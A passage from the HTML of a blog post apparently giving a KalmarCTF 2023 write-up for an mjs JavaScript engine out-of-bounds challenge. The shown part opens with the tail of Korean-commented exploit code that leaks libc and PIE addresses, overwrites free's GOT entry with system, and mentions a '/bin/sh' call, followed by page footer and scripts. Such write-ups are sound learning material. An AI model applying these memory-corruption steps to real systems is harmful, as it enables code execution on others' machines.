class="number">8</span>;</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">return</span> retval;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// mjs2가 MJS 객체 대신 environ을 가리키게 함</span></span><br><span class="line"><span class="keyword">let</span> environ = <span class="title function_">read64</span>(libc_base + <span class="number">0x1e0140</span>);</span><br><span class="line"><span class="title function_">print</span>(<span class="string">&#x27;environ value:&#x27;</span>, environ);</span><br><span class="line"></span><br><span class="line"><span class="keyword">let</span> pie_leak = <span class="title function_">read64</span>(environ - <span class="number">0x80</span>);</span><br><span class="line"><span class="title function_">print</span>(<span class="string">&#x27;pie_leak:&#x27;</span>, pie_leak);</span><br><span class="line"><span class="keyword">let</span> pie_base = pie_leak - <span class="number">0x10020</span>;</span><br><span class="line"><span class="title function_">print</span>(<span class="string">&#x27;pie_base:&#x27;</span>, pie_base);</span><br><span class="line"></span><br><span class="line"><span class="comment">// mjs2가 free_got 가리키게 한 다음에 [mjs2]에 system 주소 쓰기</span></span><br><span class="line"><span class="keyword">let</span> free_got = pie_base + <span class="number">0x2c018</span>;</span><br><span class="line"><span class="title function_">write64</span>(free_got, system);</span><br><span class="line"></span><br><span class="line"><span class="comment">// die를 호출해서 풀이도 가능</span></span><br><span class="line"><span class="comment">// die(&#x27;/bin/sh\x00&#x27;);</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// system 함수는 인자가 하나니까 첫 번째 인자를 호출하는 함수를 조작하는 것을 목표</span></span><br></pre></td></tr></table></figure>
+
+
+  </div>
+</article>
+
+
+
+        
+          <div id="footer-post-container">
+  <div id="footer-post">
+
+    <div id="nav-footer" style="display: none">
+      <ul>
+        
+          <li><a href="/">Home</a></li>
+        
+          <li><a href="/archives/">Writing</a></li>
+        
+      </ul>
+    </div>
+
+    
+    
+      <div id="toc-footer" style="display: none">
+        <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Analysis"><span class="toc-number">1.</span> <span class="toc-text">Analysis</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1"><span class="toc-number">1.1.</span> <span class="toc-text">(1)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2"><span class="toc-number">1.2.</span> <span class="toc-text">(2)</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Solve-1"><span class="toc-number">2.</span> <span class="toc-text">Solve 1</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Exploit-Code"><span class="toc-number">2.1.</span> <span class="toc-text">Exploit Code</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Solve-2"><span class="toc-number">3.</span> <span class="toc-text">Solve 2</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Exploit-Code-1"><span class="toc-number">3.1.</span> <span class="toc-text">Exploit Code</span></a></li></ol></li></ol>
+      </div>
+    
+
+    <div id="share-footer" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/"><i class="fab fa-facebook fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&text=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-twitter fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&title=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-linkedin fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&is_video=false&description=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-pinterest fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=KalmarCTF 2023 - mjs (JS Engine, OOB)&body=Check out this article: https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/"><i class="fa-solid fa-envelope fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&title=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-get-pocket fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&title=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-reddit fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&title=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-stumbleupon fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&title=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-digg fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&name=KalmarCTF 2023 - mjs (JS Engine, OOB)&description="><i class="fab fa-tumblr fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://news.ycombinator.com/submitlink?u=https://jir4vv1t.github.io/2023/03/18/230318-kalmarctf2023-mjs/&t=KalmarCTF 2023 - mjs (JS Engine, OOB)"><i class="fab fa-hacker-news fa-lg" aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+
+    <div id="actions-footer">
+        <a id="menu" class="icon" href="#" onclick="$('#nav-footer').toggle();return false;"><i class="fa-solid fa-bars fa-lg" aria-hidden="true"></i> Menu</a>
+        
+          <a id="toc" class="icon" href="#" onclick="$('#toc-footer').toggle();return false;"><i class="fa-solid fa-list fa-lg" aria-hidden="true"></i> TOC</a>
+        
+        <a id="share" class="icon" href="#" onclick="$('#share-footer').toggle();return false;"><i class="fa-solid fa-share-alt fa-lg" aria-hidden="true"></i> Share</a>
+        <a id="top" style="display:none" class="icon" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa-solid fa-chevron-up fa-lg" aria-hidden="true"></i> Top</a>
+    </div>
+
+  </div>
+</div>
+
+        
+        <footer id="footer">
+  <div class="footer-left">
+    Copyright &copy;
+    
+    
+    2026
+    jir4vv1t
+  </div>
+  <div class="footer-right">
+    <nav>
+      <ul>
+        <!--
+       --><li><a href="/">Home</a></li><!--
+     --><!--
+       --><li><a href="/archives/">Writing</a></li><!--
+     -->
+      </ul>
+    </nav>
+  </div>
+</footer>
+
+    </div>
+    <!-- styles -->
+
+
+
+  <link rel="preload" as="style" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" onload="this.onload=null;this.rel='stylesheet'"/>
+
+
+    <!-- jquery -->
+
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.0/jquery.min.js" crossorigin="anonymous"></script>
+
+
+
+
+<!-- clipboard -->
+
+  
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/clipboard.js/2.0.7/clipboard.min.js" crossorigin="anonymous"></script>
+  
+  <script type="text/javascript">
+  $(function() {
+    // copy-btn HTML
+    var btn = "<span class=\"btn-copy tooltipped tooltipped-sw\" aria-label=\"Copy to clipboard!\">";
+    btn += '<i class="fa-regular fa-clone"></i>';
+    btn += '</span>';
+    // mount it!
+    $(".highlight table").before(btn);
+    var clip = new ClipboardJS('.btn-copy', {
+      text: function(trigger) {
+        return Array.from(trigger.nextElementSibling.querySelectorAll('.code')).reduce((str,it)=>str+it.innerText+'\n','')
+      }
+    });
+    clip.on('success', function(e) {
+      e.trigger.setAttribute('aria-label', "Copied!");
+      e.clearSelection();
+    })
+  })
+  </script>
+
+
+<script src="/js/main.js"></script>
+
+<!-- search -->
+
+<!-- Baidu Analytics -->
+
+<!-- Cloudflare Analytics -->
+
+<!-- Disqus Comments -->
+
+<!-- utterances Comments -->
+
+</body>
+</html>
